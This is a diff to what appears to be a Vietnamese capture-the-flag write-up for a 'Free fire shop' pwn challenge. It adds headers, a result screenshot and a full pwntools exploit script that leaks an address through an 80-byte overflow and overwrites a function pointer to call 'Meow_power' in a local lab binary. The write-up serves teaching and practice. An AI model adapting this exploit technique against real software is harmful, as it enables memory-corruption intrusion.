@@ -399,8 +399,13 @@ p.sendlineafter(b'lua chon>',b'4')
 
 p.interactive()
 ```
+<br>
 
-<h1 align="center">Free fire shop (giải sau thi)</h1>
+  <h1 align="center">==============GIẢI SAU THI==============</h1>
+
+<br>
+
+<h1 align="center">Free fire shop</h1>
 
 # General
 
@@ -556,6 +561,7 @@ p.sendafter(b'>',p64(exe.sym['Meow_power']))  #*function overwrite
 <img width="630" height="40" alt="Screenshot 2026-12-23 100048" src="https://github.com/user-attachments/assets/8b1a2bef-7911-498a-bf14-efbc6ed8f76b" />
 <img width="630" height="250" alt="image" src="https://github.com/user-attachments/assets/5dec65ae-aaf2-4ef0-b806-5b1f0d0bcc2a" />
 
+<br><br>
 
 Đưa lại `inventory[9]` vào `active_gun`, cuối cùng gọi `shoot()` để thực thi:
 ```py
@@ -566,3 +572,46 @@ p.sendlineafter(b'>',b'6')  #shoot
 ```
 
 # Result
+
+<img width="1822" height="521" alt="image" src="https://github.com/user-attachments/assets/430c4d2e-be76-41dc-a4a0-5e456d4e336b" />
+
+# Full Script
+```py
+#!/usr/bin/env python
+from pwn import *
+context.binary=exe=ELF('./freefire')
+
+p=process(exe.path)
+
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+p.sendlineafter(b'>',b'9')
+
+p.sendlineafter(b'>',b'5')
+p.sendlineafter(b'>',b'9')
+
+p.sendlineafter(b'>',b'4')
+p.sendafter(b'>',b'A'*80)
+
+p.sendlineafter(b'>',b'4')
+p.recvuntil('A'*80)
+exe_leak=u64(p.recv(6)+b'\x00\x00')
+exe.address=exe_leak-0x47c0
+print(hex(exe_leak))
+
+payload=b'A'*80
+payload+=p64(exe_leak-8)
+p.sendafter(b'>',payload)
+
+p.sendlineafter(b'>',b'4')
+p.sendafter(b'>',p64(exe.sym['Meow_power']))
+
+p.sendlineafter(b'>',b'5')
+p.sendlineafter(b'>',b'9')
+
+p.sendlineafter(b'>',b'6')
+
+p.interactive()
+```
+
+<h1 align="center">Pet shop</h1>
